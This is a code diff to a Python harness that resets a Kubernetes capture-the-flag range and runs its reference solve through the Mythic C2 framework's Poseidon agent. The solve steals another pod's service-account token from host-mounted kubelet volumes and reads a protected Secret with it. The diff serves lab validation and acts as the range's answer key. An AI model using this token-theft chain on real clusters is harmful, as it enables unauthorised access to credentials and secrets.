@@ -33,6 +33,7 @@ import importlib.util
 import json
 import os
 from pathlib import Path
+import re
 import stat
 import subprocess
 import sys
@@ -49,8 +50,11 @@ REGISTRY = k3s_range.REPO_ROOT / "ludus" / "poseidon-kubernetes" / "snapshots.js
 BOOTSTRAP = k3s_range.REPO_ROOT / "skills" / "sage-callback-bootstrap" / "scripts" / "bootstrap_payloads.py"
 LAYOUTS = ("host-mounted", "container-only")
 CAPACITY_MAX_AGE = 15 * 60
-WITNESS_COMMANDS = ("cat", "curl")
-BENIGN_TASK = ("cat", "/proc/self/mountinfo")
+# Poseidon commands the reset and the witness issue. The ceded pod is busybox: Poseidon's `shell` always runs
+# /bin/bash, which it lacks, and `cat` sizes its read from stat, so it returns nothing for /proc files; `run` executes
+# busybox's own binaries directly, and `curl` expands $NAME only from Poseidon's own setenv, never the process.
+WITNESS_COMMANDS = ("cat", "curl", "getenv", "run")
+BENIGN_TASK = ("run", {"path": "/bin/cat", "args": ["/proc/self/mountinfo"]})
 CEDED_POD = "ceded"
 OK, REFUSED, NOT_READY, FAILED, TRANSPORT = 0, 2, 3, 4, 5
 
@@ -501,13 +505,15 @@ async def reset(args, binding, registry, entry, mythic, *, now=now_utc, sleep=as
             raise StepFailed(f"the benign task failed: {exc}") from None
         output = await mythic.task_output(task.get("id"))
         names_pod = bool(ceded) and ceded in output
-        ok = bool(task.get("completed")) and names_pod
+        ok = bool(task.get("completed")) and "error" not in str(task.get("status") or "") and names_pod
         facts = {"task_display_id": task.get("display_id"), "task_id": task.get("id"), "status": task.get("status"),
                  "output_sha256": _sha(output.encode()), "output_names_ceded_pod": names_pod}
         run.step(step, {"command": BENIGN_TASK[0], "params": BENIGN_TASK[1], **facts}, ok, **facts)
         if not ok:
             raise StepFailed("the benign task did not return fresh output naming the ceded pod")
-        run.summary["benign_task_display_id"] = task.get("display_id")
+        # Mythic numbers a task's display ID per operation, so each fresh operation's first task is 1; the
+        # task's own ID is global and is what isolation compares across restores.
+        run.summary.update({"benign_task_display_id": task.get("display_id"), "benign_task_id": task.get("id")})
     except StepFailed as exc:
         run.summary["failure"] = str(exc)
         return run.finish(FAILED, failed=step, cleanup="stopped; range and callback left as they are for evidence")
@@ -526,26 +532,45 @@ async def reset(args, binding, registry, entry, mythic, *, now=now_utc, sleep=as
 
 # Witness: the reference solve as Poseidon tasks -----------------------------------------------------------------
 
-API_BASE = "https://$KUBERNETES_SERVICE_HOST:443"
 OWN_TOKEN = "/var/run/secrets/kubernetes.io/serviceaccount/token"
+TOKEN_VOLUME_PREFIX = "kube-api-access-"  # the target's service-account token; `vault-token` beside it is a decoy
 
 
 def _parse_json_body(text):
     try:
-        return json.loads(text)
+        body = json.loads(text)
     except ValueError:
         return {}
+    return body if isinstance(body, dict) else {}
 
 
-async def witness_task(mythic, callback_id, command, params, timeout):
+def _api_base(environment: str):
+    """https://<host>:<port> from the agent's own environment (Poseidon `getenv`), or None. The host must be an IP
+    address or a DNS name and the port a number, so nothing else can reach the curl URL."""
+    values = dict(line.split("=", 1) for line in environment.splitlines() if "=" in line)
+    host = values.get("KUBERNETES_SERVICE_HOST", "").strip()
+    port = (values.get("KUBERNETES_SERVICE_PORT_HTTPS") or values.get("KUBERNETES_SERVICE_PORT") or "").strip()
+    if not port.isdigit() or not re.fullmatch(r"[A-Za-z0-9.-]+|[0-9a-fA-F:]+", host or "-"):
+        return None
+    return f"https://[{host}]:{port}" if ":" in host else f"https://{host}:{port}"
+
+
+async def witness_task(mythic, callback_id, command, params, timeout, steps=None):
+    """One Poseidon task; returns (task, output, ok). A task that ends in an error status (a missing file, a refused
+    connection) is ok=False with its output dropped, so an error text is never parsed as data."""
     task = await mythic.run_task(command, params, callback_id, timeout)
-    return task, await mythic.task_output(task.get("id"))
+    ok = bool(task.get("completed")) and "error" not in str(task.get("status") or "")
+    output = await mythic.task_output(task.get("id")) if ok else ""
+    if steps is not None:
+        steps.append({"command": command, "task_id": task.get("id"), "task_display_id": task.get("display_id"),
+                      "ok": ok})
+    return task, output, ok
 
 
 async def witness(args, binding, mythic, *, timeout) -> dict:
     """Solve the CTF as Poseidon tasks on the run's callback and write witness.json (task IDs, request labels and
-    the found values as digests). Raw tokens live only in the task transport and this process; only fragment digests
-    are recorded."""
+    the found values as digests). Both layouts run the same steps; the layout decides how far they get. Raw tokens
+    live only in the task transport and this process; only fragment digests are recorded."""
     run_dir = Path(args.run_dir)
     summary = json.loads((run_dir / "run.json").read_text(encoding="utf-8"))
     callback_id, target_uid, layout = (summary.get("callback_display_id"), summary.get("target_uid"),
@@ -553,54 +578,62 @@ async def witness(args, binding, mythic, *, timeout) -> dict:
     run_id = run_dir.name
     if not callback_id:
         raise StepFailed("the run has no callback to task")
-    requests = []
-    record = {"layout": layout, "callback_display_id": callback_id, "run_id": run_id, "requests": requests}
+    requests, steps = [], []
+    record = {"layout": layout, "callback_display_id": callback_id, "run_id": run_id, "requests": requests,
+              "steps": steps}
+    task = lambda command, params: witness_task(mythic, callback_id, command, params, timeout, steps)
 
-    _, mounts = await witness_task(mythic, callback_id, "shell", "cat /proc/self/mountinfo", timeout)
-    _, markers = await witness_task(mythic, callback_id, "shell",
-                                    "cat /host/etc/fixture/marker 2>/dev/null; echo '---'; "
-                                    "cat /etc/fixture/marker 2>/dev/null", timeout)
-    node_marker, _, container_marker = markers.partition("---")
+    _, mounts, _ = await task("run", {"path": "/bin/cat", "args": ["/proc/self/mountinfo"]})
+    _, node_marker, _ = await task("cat", "/host/etc/fixture/marker")
+    _, container_marker, _ = await task("cat", "/etc/fixture/marker")
+    host_mount = any(line.split()[4:5] == ["/host"] for line in mounts.splitlines())
     host_present = bool(node_marker.strip())
-    record["host_marker"] = {"host_present": host_present, "host_is_node_root": bool(
-        layout == "host-mounted" and host_present and node_marker.strip() != container_marker.strip()
-        and "/host" in mounts)}
+    record["host_marker"] = {"host_present": host_present, "host_mount": host_mount, "host_is_node_root": bool(
+        host_present and host_mount and node_marker.strip() != container_marker.strip())}
 
-    _, own = await witness_task(mythic, callback_id, "shell", f"cat {OWN_TOKEN}", timeout)
+    _, environment, _ = await task("getenv", "")
+    api = _api_base(environment)
+    record["api_base_found"] = api is not None
+    _, own, _ = await task("cat", OWN_TOKEN)
+    fragment1, route_data = "", {}
     ua_route = f"sage-witness/{run_id}/route"
-    _, route_body = await witness_task(mythic, callback_id, "curl", {
-        "url": f"{API_BASE}/api/v1/namespaces/target/configmaps/route", "method": "GET",
-        "headers": [f"Authorization: Bearer {own.strip()}", f"User-Agent: {ua_route}"]}, timeout)
-    route_data = (_parse_json_body(route_body).get("data") or {})
-    fragment1 = route_data.get("fragment", "")
+    if api and own.strip():
+        _, route_body, _ = await task("curl", {
+            "url": f"{api}/api/v1/namespaces/target/configmaps/route", "method": "GET",
+            "headers": [f"Authorization: Bearer {own.strip()}", f"User-Agent: {ua_route}"]})
+        route_data = _parse_json_body(route_body).get("data") or {}
+        fragment1 = route_data.get("fragment", "") if isinstance(route_data, dict) else ""
     requests.append({"step": "route", "user_agent": ua_route, "scored": True, "found": bool(fragment1)})
     record["route_fragment_sha256"] = _sha(fragment1.encode()) if fragment1 else None
 
-    if layout == "host-mounted":
-        target_ns = route_data.get("target_namespace", "target")
-        secret_name = route_data.get("secret", "protected")
-        projected = f"/host/var/lib/kubelet/pods/{target_uid}/volumes/kubernetes.io~projected"
-        _, ls = await witness_task(mythic, callback_id, "shell",
-                                   f"ls -d {projected}/kube-api-access-* 2>/dev/null", timeout)
-        token_dir = ls.strip().splitlines()[-1].strip() if ls.strip() else ""
-        _, target_token = await witness_task(mythic, callback_id, "shell", f"cat {token_dir}/token", timeout) \
-            if token_dir else (None, "")
+    # The target's token through /host: list its projected volumes, take the service-account one (never the decoy
+    # beside it), read its token, then read the Secret as the target identity. In the container-only layout the
+    # listing fails, so no target token and no Secret read follow.
+    target_ns = route_data.get("target_namespace", "target") if isinstance(route_data, dict) else "target"
+    secret_name = route_data.get("secret", "protected") if isinstance(route_data, dict) else "protected"
+    projected = f"/host/var/lib/kubelet/pods/{target_uid}/volumes/kubernetes.io~projected"
+    _, listing, _ = await task("run", {"path": "/bin/ls", "args": ["-1", projected]})
+    volumes = sorted(name.strip() for name in listing.splitlines() if name.strip().startswith(TOKEN_VOLUME_PREFIX))
+    record["target_token_volume_visible"] = bool(volumes)
+    target_token = ""
+    if volumes:
+        _, target_token, _ = await task("cat", f"{projected}/{volumes[0]}/token")
+    record["token_selected"] = "intended" if target_token.strip() else None
+    fragment2 = ""
+    if api and target_token.strip():
         ua_secret = f"sage-witness/{run_id}/secret"
-        _, secret_body = await witness_task(mythic, callback_id, "curl", {
-            "url": f"{API_BASE}/api/v1/namespaces/{target_ns}/secrets/{secret_name}", "method": "GET",
-            "headers": [f"Authorization: Bearer {target_token.strip()}", f"User-Agent: {ua_secret}"]}, timeout)
+        _, secret_body, _ = await task("curl", {
+            "url": f"{api}/api/v1/namespaces/{target_ns}/secrets/{secret_name}", "method": "GET",
+            "headers": [f"Authorization: Bearer {target_token.strip()}", f"User-Agent: {ua_secret}"]})
         encoded = (_parse_json_body(secret_body).get("data") or {}).get("fragment", "")
         try:
             fragment2 = base64.b64decode(encoded).decode() if encoded else ""
         except (ValueError, UnicodeDecodeError):
             fragment2 = ""
         requests.append({"step": "secret", "user_agent": ua_secret, "scored": True, "found": bool(fragment2)})
-        record["secret_fragment_sha256"] = _sha(fragment2.encode()) if fragment2 else None
-        record["result_pair_sha256"] = _sha((fragment1 + "\n" + fragment2).encode()) if (
-            fragment1 and fragment2) else None
-        record["token_selected"] = "intended"
-    else:
-        record.update({"secret_fragment_sha256": None, "result_pair_sha256": None, "token_selected": None})
+    record["secret_fragment_sha256"] = _sha(fragment2.encode()) if fragment2 else None
+    record["result_pair_sha256"] = _sha((fragment1 + "\n" + fragment2).encode()) if (fragment1 and fragment2) \
+        else None
     record["used_container_decoy"] = False
     k3s_reset.write_record(run_dir / "witness.json", record)
     return record
